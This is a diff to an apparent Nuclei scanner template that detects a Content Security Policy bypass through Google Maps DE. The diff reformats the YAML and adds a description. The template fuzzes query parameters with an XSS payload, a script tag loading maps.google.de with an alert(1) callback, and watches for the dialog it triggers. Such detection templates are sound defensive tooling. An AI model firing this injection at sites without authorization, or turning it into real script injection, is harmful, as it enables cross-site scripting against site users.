@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,google-maps-de,vuln
 
+  description: A Content Security Policy (CSP) designed to protect your website can be bypassed due to a misconfiguration related to Google Maps DE. This could allow malicious scripts to run on your site, potentially stealing user data or defacing content. Your IT or web development team should review and update the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "google.de"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "google.de"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: google_maps_de_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: google_maps_de_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://maps.google.de/maps/api/js?sensor=false&callback=alert(1)"></script>'
+  payloads:
+    injection:
+    - '<script src="https://maps.google.de/maps/api/js?sensor=false&callback=alert(1)"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "google_maps_de_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "google_maps_de_csp_xss == true"
 # digest: 4b0a004830460221009e48ade3a3b5c56e918567b502bb8dd637300d22da794de0516f7cebca97fddc0221008a5050736ee2fb0549d8b545ec735003e364360b6457134a4343ff7be6b8441a:922c64590222798bb761d5b6d8e72950
